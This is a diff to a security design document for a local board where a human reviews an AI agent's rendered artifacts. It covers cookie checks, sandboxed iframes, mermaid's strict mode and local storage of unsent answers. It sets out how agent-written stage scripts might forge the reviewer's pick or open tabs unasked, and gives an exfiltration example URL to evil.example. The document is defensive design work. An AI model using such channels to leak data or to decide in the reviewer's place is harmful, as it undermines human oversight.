@@ -106,18 +106,18 @@ loopback name, `https://<away name>` away, so a page on one is another site to t
 Reads with the session cookie are held to the same check, and that cookie is `SameSite=Strict`, so a
 browser sends it on nothing another site starts. One thing is opened to another site: a tapped link
 to a board opens it, on a second cookie, `cb_tap` (ADR 159). That one is `SameSite=Lax`, so it travels
-when you follow a link, and is accepted for a `GET` of `/b/<id>` alone: not `/` or `/boards`, whose
-cards answer in one click, and no API, event stream, asset, image or write. It renews no sign-in and
-its value is not the session's. The request may carry no `Origin`, may be no prefetch, and where the
+when you follow a link, and is accepted for a `GET` of `/b/<id>` alone: not `/`, `/flow` or `/boards`,
+where one click writes (Done on a step, the timer's buttons), no mission's front page, and no API,
+event stream, asset, image or write. It renews no sign-in and its value is not the session's. The request may carry no `Origin`, may be no prefetch, and where the
 browser sends `Sec-Fetch-*` must be a top-level navigation to a document. The page that linked it
 reads nothing: the board opens in its own tab, its pages send `Cross-Origin-Opener-Policy:
 same-origin` and refuse to be framed, the id is 128 random bits, and that `GET` writes nothing. Once
 open, the page's own requests are the board's, and carry the session cookie.
 
-The tap cookie also decides what a refused list says. A link followed to `/` or `/boards` from another
-site, or in a browser that sends no `Sec-Fetch-Site`, still answers 401, with a page saying the browser
-is signed in and the address to type. That page has no link, button or script, so the second click of
-a double click baited on another page lands on nothing.
+The tap cookie also decides what a refused list says. A link followed to `/`, `/flow` or `/boards` from
+another site, or in a browser that sends no `Sec-Fetch-Site`, still answers 401, with a page saying
+the browser is signed in and the address to type. That page has no link, button or script, so the
+second click of a double click baited on another page lands on nothing.
 
 None of that rests on `Sec-Fetch-*`, which a browser may leave off a request to `http://127.0.0.1`:
 in one that does, the session cookie still stays off another site's link. What `SameSite` does not tell apart is
@@ -547,6 +547,16 @@ vendored `marked`/`prismjs` above, which never execute at all — they are used 
 tokenizers, walked and escaped by hand. Worth pricing on its own terms rather than folding into
 the paragraph above.
 
+What it runs on is the agent's to write. A diagram's source reaches the engine in that origin from a
+board's own diagram, from a stage that asks the board to draw one (below), from a graph drawn into a
+saved go page or landing, and on a mission's front page, which draws the first graph of its go page
+(`src/front-page.mjs`) under the same cookie a board page holds. What keeps the source inert there is
+the engine's own `strict` level, which binds no script to a node and cleans the drawing before handing
+it over. It is the engine's default and nothing here sets `securityLevel`, so nothing here can loosen
+it: a directive inside a source that names it is ignored by the engine, and a stage's config passes a
+list that leaves it out. `test/check-front-page.mjs` holds that for the front page and
+`test/check-mermaid-stage.mjs` for a stage.
+
 mermaid 11.16.1 — upstream's own single self-contained IIFE build, `dist/mermaid.min.js`, not
 the ESM entry — is vendored at `src/vendor/mermaid/mermaid.min.js`, byte-identical to the npm
 publish and digest-pinned in `test/fixtures/vendor-manifest.json` alongside every other
@@ -572,17 +582,15 @@ hole that closes, only one it no longer leaves open to whoever can serve a path 
 else's CDN. What changed is narrower: the bytes are now fixed, local and digest-checked, rather
 than fetched live from a host nobody here controls.
 
-It cost something, and the cost is worth naming here rather than only in a functional changelog,
-because someone re-reading this section later will otherwise be tempted to re-admit the host. An
-`html` stage renders at an opaque origin (`sandbox="allow-scripts"`, no `allow-same-origin`), where
-`'self'` matches nothing and a relative URL resolves to nothing — so a stage cannot reach the
-vendored engine at all. The old CDN clause was a *host* source, which does match from an opaque
-origin, and that is what used to let a rendered artifact draw its own mermaid diagrams. Dropping it
-removed the only source a stage ever had: an artifact carrying diagrams now shows its raw mermaid
-source instead, immediately and unconditionally. That degradation was accepted deliberately. The
-alternative is re-admitting an external host into `script-src`, which would hand back the exact
-read-every-board-and-forge-an-answer exposure described just above — a worse trade than a diagram
-rendering as text.
+An `html` stage draws its diagrams with the same bytes, and no external host was let back into
+`script-src` for it (ADR 108). On a served board a stage that names the `mermaid` class is given the
+engine as a script of its own: the policy it inherits still reads `'self'` as the board's, so the
+engine runs inside the sealed frame, with a stage's reach and no more. In a board opened from disk no
+frame may load a `file:` script, so the stage posts its source to the board page, which draws it in
+its own origin and posts the drawing back. That request is agent-authored like every message on the
+channel: its shape, count and size are checked, two keys of its config pass (`theme` and
+`themeVariables`), and the reply goes to the frame that asked. A library an artifact names by web
+address still loads nothing.
 
 `'self'` is what admits every sibling — script, stylesheet and the mermaid engine alike — on
 both surfaces a page can be read on: served, the origin is the daemon's; opened from Finder,
@@ -609,14 +617,26 @@ carrying that particular weight.
 #### The agent answering its own question
 
 The `choose-between-rendered-variants` widget
-puts a rendered block inside each option, and that block may be an HTML stage — an iframe
-running script the *agent* wrote, sitting inside the control the *reviewer* uses to decide.
-So the stage is given no way to reach that decision: inside an option's card the iframe is
-`pointer-events: none`, the selecting click lands on the card in the parent document, and
-no stage-to-parent message can select anything. The distinction this rests on is the one
-that is easy to lose: validating a message's origin and re-deriving its frame from the live
-DOM proves only that *a stage* sent it, never that *a human* did. A stage may propose (mint
-a comment); it may never decide.
+gives each option a rendered block, and that block may be an HTML stage — an iframe running
+script the *agent* wrote, inside or beside the control the *reviewer* uses to decide. So the
+stage is given no way to reach that decision, wherever it is drawn:
+
+- **In a page's flow** (a question on a go page or a landing) it sits inside the option's card.
+  There the iframe is `pointer-events: none`, and the selecting click lands on the card in the
+  parent document.
+- **On a question's own page** it is live, beside the question (ADR 174): the reviewer scrolls it,
+  uses it and comments on it. The pick is the option's button in the board's own document, and
+  nothing done in the stage reaches it.
+- **At full size** it is live too, and Pick is a button in the board's own bar (ADR 181).
+
+No stage-to-parent message can select anything in any of the three. One message comes near it at full
+size: a frame holding the focus may send a navigation key, and an arrow changes the picture in view,
+so the option Pick stands for (ADR 172). A stage's script could send one as the pointer comes down on
+Pick, so Pick does nothing for a moment after a frame's key changed the picture.
+
+The distinction this rests on is the one that is easy to lose: validating a message's origin and
+re-deriving its frame from the live DOM proves only that *a stage* sent it, never that *a human* did.
+A stage may propose (mint a comment, turn to another picture); it may never decide.
 
 #### The one outbound path a stage has
 
@@ -626,21 +646,27 @@ board page as a `link` message, which the page opens in a new tab **at once**. T
 the only way anything a stage supplies ever leaves the machine, so the page validates before it
 opens: at most 4096 characters, **parsed** by `new URL` rather than pattern-matched, `http:` or
 `https:` only, and accepted only from a genuine stage (origin `null`, then `event.source`
-re-derived from the live DOM), like every other message on that channel. Every other scheme
+re-derived from the live DOM), like every other message on that channel, and only while that
+stage's frame holds the page's focus. Every other scheme
 (`javascript:`, `file:`, `data:`, a relative path) opens nothing and navigates nothing.
 
 The tab is opened by the board page rather than from inside the frame: the sandbox keeps
 `allow-scripts` alone (no `allow-popups`), so the frame cannot open one at all, and
 `window.open(href, '_blank', 'noopener')` is what stops the opened page reaching back through
 `window.opener` into a board that holds every answer on it. The reviewer's click inside the
-frame gives the ancestor document its user activation, so this is an open the popup blocker
-lets through; a `link` posted by a stage's own script with no click behind it has no activation
-to spend and meets that blocker.
+frame gives the frame the focus and the ancestor document its user activation, so this is an open
+the popup blocker lets through.
+
+The blocker alone does not tell that click from a script's own `link`: a press anywhere on the board
+activates the page for a few seconds. The focus rule does, for a frame the reader is not in. It
+leaves the frame that has the focus, which a click in it gives it, and which full size and Show give
+the picture or the step on screen so that its keys work. While a frame has it, that stage's script
+can open a tab nobody clicked for, one for each press the reader makes.
 
 **The risk this accepts**: an address is a channel. A hostile stage script can read nothing
 outside its own document, but it can compose `https://evil.example/?d=<whatever the artifact
 itself carries>`, dress it as an ordinary link, and have that address open on the reviewer's
-click before they read where it went. The address is not shown or confirmed first, by decision:
+click, or on another press while its frame has the focus, before they read where it went. The address is not shown or confirmed first, by decision:
 Chrome's own hover bubble already names a link's target, and the artifacts this board shows are
 the ones its own agent authored. A strip showing the full address with Open and Dismiss was
 built and reverted for that reason; what it cost was one extra click per link. `PROTOCOL.md`,
@@ -648,7 +674,7 @@ built and reverted for that reason; what it cost was one extra click per link. `
 
 #### A mock saved as its own file
 
-Download on a mock's Pull-out, and Download round on a round that is one mock drawn full page,
+Download on a mock at full size, and Download round on a round that is one mock drawn full page,
 save the mock's own source as a page, scripts included (`ADR.md` entry 154). This is the one
 place agent-authored script leaves the sandboxed stage: the saved file runs it wherever the
 reader opens it, with no sandbox and none of the board's policy. It is a reader's deliberate
@@ -692,6 +718,20 @@ hold could not run or send anything. A link in it is an ordinary link and opens 
 
 The store and the daemon logs are owner-only (0700); the
 logs carry your own questions and answers, so they get the same posture as the store.
+
+What you have typed and not sent is not in the store. It stays in the browser you typed it in
+(ADR 175; `PROTOCOL.md`, "Unsent answers"): picks, notes, queued comments and an open comment box in
+`localStorage`, pasted pictures in IndexedDB, as plain text and plain bytes. The daemon sees none of
+it before Send. Each address keeps its own, so what was typed at the away name lies on the device it
+was typed on, under that name, and at `127.0.0.1` under that address and this port, where another
+server on this Mac cannot read it as it can the cookie. It goes when its round is sent, when an amend
+changes the question it answers, 30 days after the round was last changed, or when the browser holds
+over 2,000,000 characters or 200 MB of pictures, other boards' oldest rounds first. The pages of the
+board do that deleting, so a browser that never opens one again keeps what it has.
+
+**Signing out does not clear it.** After the secret changes, or `off`, the board is closed to that
+browser, and what was typed there is still in its profile for anyone who uses the profile. Clearing
+the browser's data for that address removes it.
 
 ### Known and unclosed
 
@@ -844,7 +884,8 @@ boards, which is the same statement as "the store is owner-only" above.
   as long as the browser is used ("Any other HTTP server on your machine" above).
 - An away tab counts for opening and banners as any tab does: one left open on another Mac means a
   new board raises a banner on this one instead of opening.
-- A board page may stay in a browser's storage on the device that read it.
+- A board page may stay in a browser's storage on the device that read it, and what was typed there
+  and not sent does, past a sign-out ("Your review content at rest" above).
 - A link's page is shown to whoever holds the link for its 10 minutes, and the first to press its
   button is the one signed in. The link is printed in the terminal that made it.
 - `off` does not void a link already made: it works again if `on` follows inside its 10 minutes.
